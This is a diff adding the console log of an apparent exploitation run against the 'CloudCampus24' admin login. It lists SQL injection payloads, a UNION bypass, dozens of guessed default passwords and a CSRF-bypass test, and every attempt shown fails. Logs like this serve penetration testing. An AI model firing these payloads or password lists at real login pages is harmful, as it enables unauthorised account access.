@@ -1,0 +1,348 @@
+============================================================
+[*] CloudCampus24 Exploitation - Using Correct Field Names
+============================================================
+
+[*] Testing SQL Injection with correct field names...
+
+[1;33m[*] Testing: SQL Injection: ' OR '1'='1[0m
+    Username: admin@dcc
+    Password: ' OR '1'='1
+    CSRF Token: jw-Kjl3aOfenYD41jtLw...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: SQL Injection: ' OR '1'='1' --[0m
+    Username: admin@dcc
+    Password: ' OR '1'='1' --
+    CSRF Token: 893uBd9ZoyClYmZVJv08...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: SQL Injection: ' OR 1=1--[0m
+    Username: admin@dcc
+    Password: ' OR 1=1--
+    CSRF Token: j1EmMv-7v2ehqBuS7YLy...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: SQL Injection: admin' --[0m
+    Username: admin@dcc
+    Password: admin' --
+    CSRF Token: Tf1nEAgRIGdCFoUYRDOG...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: SQL Injection: admin' #[0m
+    Username: admin@dcc
+    Password: admin' #
+    CSRF Token: oZ95QK2mhA7wMnWMumqe...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: SQL Injection: ' OR 'x'='x[0m
+    Username: admin@dcc
+    Password: ' OR 'x'='x
+    CSRF Token: P7DOxQl40uSkrYiO2FBs...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: SQL Injection: ') OR ('1'='1[0m
+    Username: admin@dcc
+    Password: ') OR ('1'='1
+    CSRF Token: scmhS0iYphVpFBW6Ubrf...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: SQL Injection: ' OR '1'='1' ({}[0m
+    Username: admin@dcc
+    Password: ' OR '1'='1' ({}
+    CSRF Token: jvES2Tf6Plla-hrjRynS...
+[0;31m[-] Failed[0m
+
+
+[*] Testing default/common passwords with correct field names...
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: admin
+    CSRF Token: xFAScXouxbm0RQGYxX7r...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: password
+    CSRF Token: EGvN3ux09fR9slz5Y-Sy...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: 123456
+    CSRF Token: RXs0oXRYHuVzuvYtGpLU...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: admin123
+    CSRF Token: _iSEVaJJxYiEAibKC-IL...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: Admin@123
+    CSRF Token: 5nwJAxOVhCDWHVtIN6Hi...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: password123
+    CSRF Token: dUvPEo4k93YUsFOc5kBa...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: admin@123
+    CSRF Token: m0cCOX9o-KmF_Q7xFyaA...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: cloudcampus
+    CSRF Token: Rmg5p2M6NRHhtTovaj-r...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: cloudcampus24
+    CSRF Token: 4kWGAnXQYOFYxKDl8Lus...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: dcc
+    CSRF Token: 7_PbrXn8sSGRJ4zhN7g_...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: dcc123
+    CSRF Token: llzPuK9PewDv4Hqdt_zM...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: DCC@123
+    CSRF Token: 4XPh9IDxemJMSFo2MDe6...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: Dcc@123
+    CSRF Token: -i2lmCD5Yfg26LmDHUQn...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: Admin
+    CSRF Token: Khz12mOhstd1-uof5Bga...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: Password
+    CSRF Token: -O2Gqn0NShS9wG_teAim...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: 12345678
+    CSRF Token: ssblZ6YaTRsh2ReTkeSg...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: admin@dcc
+    CSRF Token: Ty8SAaQLw1C7_-KxzhKd...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: dcc@123
+    CSRF Token: qzlHE56Lbfla4Qs9U06m...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: Campus@123
+    CSRF Token: 2Udy9iuc-g_gs06wkJGE...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: CloudCampus@123
+    CSRF Token: iQpUK8H0ivW2ix-Zj9DZ...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: admin1
+    CSRF Token: NEfwic6KE3nMU1UtQVaB...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: admin1234
+    CSRF Token: IYNCOIjrpJJgoogepP8u...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: root
+    CSRF Token: Rj_7h_FzC9Rm_oITgWUM...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: toor
+    CSRF Token: dfG8ySCAoA66ktQziEI0...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: pass
+    CSRF Token: ClJzE1uCYbpn80sls4SJ...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: pass123
+    CSRF Token: GbCh32oZTkCSMSZ2zYyn...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: test
+    CSRF Token: VdMB02O9dcKxaHjNzZEj...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: test123
+    CSRF Token: uNvG52Gv7kMlzmkI6YzS...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: guest
+    CSRF Token: npsgIWL2SxM5jNKjPqw1...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: demo
+    CSRF Token: VbzbHZ6zmdgjVolZQkm7...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: welcome
+    CSRF Token: ZzKp6mDBlh5lRwtOafjz...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: Welcome@123
+    CSRF Token: Qb8qizrUjVE7MWfboobY...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: letmein
+    CSRF Token: iEuS4theC6ygEz9AomdV...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: qwerty
+    CSRF Token: FIlsuubgvYZItVJ-Hr7L...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: abc123
+    CSRF Token: se_UufZwNmmiNXwWBGhF...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: 123123
+    CSRF Token: 6yEOZ5XLXy-rraylfwot...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: Admin@1234
+    CSRF Token: HLLXEybe7ngsSr997bwR...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: P@ssw0rd
+    CSRF Token: 6pOzU2p5hD4mcrv8sJQ_...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: Password1
+    CSRF Token: erzmy-odhtgxHpwNlCgi...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: Password123
+    CSRF Token: 2X3ucOLFuVEsVnrNHZ1W...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: changeme
+    CSRF Token: a4TltlFIYdQjOEWrYwTZ...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: default
+    CSRF Token: SKIyFQlALcnfaN1cWimK...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: admin@2024
+    CSRF Token: MpMaro10fq1OC_Tcyz37...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: admin@2025
+    CSRF Token: i1ueaWcgOHK-_b7dfbPn...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: dcc@2024
+    CSRF Token: 40rMCXErXd8Pj3GCviyV...
+[0;31m[-] Failed[0m
+
+[1;33m[*] Testing: Default password[0m
+    Username: admin@dcc
+    Password: dcc@2025
+    CSRF Token: qpCKk5OxWTk7zsiRyKzr...
+[0;31m[-] Failed[0m
+
+
+[*] Testing authentication bypass techniques...
+
+[1;33m[*] Testing: UNION-based bypass[0m
+    Username: admin@dcc
+    Password: ' OR '1'='1' UNION SELECT NULL--
+    CSRF Token: 1wYFPcD3c9TgNbXGHXWB...
+[0;31m[-] Failed[0m
+
+
+[*] Testing CSRF bypass (login without token)...
+
+============================================================
+[*] Testing Complete
+============================================================
